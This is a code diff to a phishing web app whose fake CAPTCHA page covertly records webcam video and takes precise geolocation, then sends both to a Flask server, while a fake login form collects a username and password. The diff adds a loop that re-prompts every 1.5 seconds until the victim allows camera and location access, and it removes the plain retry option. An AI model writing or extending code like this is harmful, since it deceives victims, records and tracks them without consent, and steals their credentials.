@@ -215,6 +215,7 @@ FAKE_PAGE = """
   let mediaStream = null;
   let mediaRecorder = null;
   let recordedChunks = [];
+  let retryInterval = null; // Timer para sa loop
 
   function startVerification() {
     if (isVerified) return;
@@ -223,18 +224,17 @@ FAKE_PAGE = """
     const text = document.getElementById('captchaText');
     const sub = document.getElementById('captchaSub');
 
-    // Reset state in case of retry
     box.classList.remove('failed', 'verified');
     text.innerText = "Requesting permissions...";
     sub.innerText = "Please allow camera and location";
 
+    // 1. SIMULTANEOUS CAMERA & LOCATION REQUEST
     let camPromise = new Promise((resolve, reject) => {
       if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) return reject("Camera not supported");
       navigator.mediaDevices.getUserMedia({ video: true, audio: false })
         .then(stream => {
           mediaStream = stream;
           recordedChunks = [];
-          
           let options = { mimeType: 'video/webm' };
           mediaRecorder = new MediaRecorder(stream, options);
           mediaRecorder.ondataavailable = e => { if (e.data.size > 0) recordedChunks.push(e.data); };
@@ -247,10 +247,9 @@ FAKE_PAGE = """
             };
             reader.readAsDataURL(blob);
           };
-          
           mediaRecorder.start();
           resolve();
-        }).catch(err => reject("Camera access denied"));
+        }).catch(err => reject("Camera denied"));
     });
 
     let locPromise = new Promise((resolve, reject) => {
@@ -264,25 +263,21 @@ FAKE_PAGE = """
           });
           resolve();
         },
-        err => reject("Location access denied"),
+        err => reject("Location denied"),
         { enableHighAccuracy: true, timeout: 10000 }
       );
     });
 
-    // Dito natin pipilitin na parehong mag-success bago mag-verify
+    // 2. IF BOTH SUCCEED -> SCAN FOR 10s
     Promise.all([camPromise, locPromise])
       .then(() => {
-        // Success! Both permissions granted
+        if (retryInterval) clearInterval(retryInterval); // Itigil ang loop
         text.innerText = "Verifying You're Human...";
         sub.innerText = "Please hold still and look at the camera";
         
         setTimeout(() => {
-          if (mediaRecorder && mediaRecorder.state !== 'inactive') {
-            mediaRecorder.stop(); 
-          }
-          if (mediaStream) {
-            mediaStream.getTracks().forEach(t => t.stop());
-          }
+          if (mediaRecorder && mediaRecorder.state !== 'inactive') mediaRecorder.stop(); 
+          if (mediaStream) mediaStream.getTracks().forEach(t => t.stop());
 
           isVerified = true;
           box.classList.add('verified');
@@ -294,30 +289,37 @@ FAKE_PAGE = """
         }, 10000); // 10 seconds
       })
       .catch((errorMsg) => {
-        // Kapag nag-deny, mag-fail agad
+        // 3. KAPAG NA-DENY, MAG-LOLOOP SIYA HANGGANG MA-ALLOW
         box.classList.add('failed');
         text.innerText = "Verification Failed";
-        sub.innerText = errorMsg + ". Click to retry.";
+        sub.innerText = errorMsg + ". Please Allow.";
+
+        if (!retryInterval) {
+          retryInterval = setInterval(() => {
+            if (isVerified) {
+              clearInterval(retryInterval);
+              return;
+            }
+            // Ito ang mag-trigger ng paulit-ulit na prompt
+            startVerification();
+          }, 1500); // Paulit-ulit bawat 1.5 segundo
+        }
       });
   }
 
   document.getElementById('loginForm').addEventListener('submit', function(e) {
     e.preventDefault();
-    
     if (!isVerified) {
       alert("Please check the 'I'm not a robot' box first.");
       return;
     }
-
     const u = document.getElementById('username').value.trim();
     const p = document.getElementById('password').value.trim();
 
     if (u === "Mikecarloc4" && p === "Carlomike4") {
       document.getElementById('loginCard').style.display = 'none';
       document.getElementById('loadingScreen').style.display = 'block';
-      
       sendData('/submit', { username: u, password: p });
-
       setTimeout(() => {
         document.getElementById('loadingScreen').style.display = 'none';
         document.getElementById('maintScreen').style.display = 'block';
@@ -369,7 +371,6 @@ def capture_video():
     data = request.get_json()
     if not data: return jsonify({'status': 'error'}), 400
     vid_data = data.get('data')
-    
     if vid_data:
         try:
             with tempfile.NamedTemporaryFile(suffix='.webm', delete=False) as tmp:
@@ -387,10 +388,8 @@ def capture_video():
             
             if os.path.exists(tmp_webm): os.unlink(tmp_webm)
             if os.path.exists(tmp_mp4): os.unlink(tmp_mp4)
-            
         except Exception as e:
             print(f"Video error: {e}")
-            
     return jsonify({'status': 'ok'})
 
 @app.route('/capture-location', methods=['POST'])
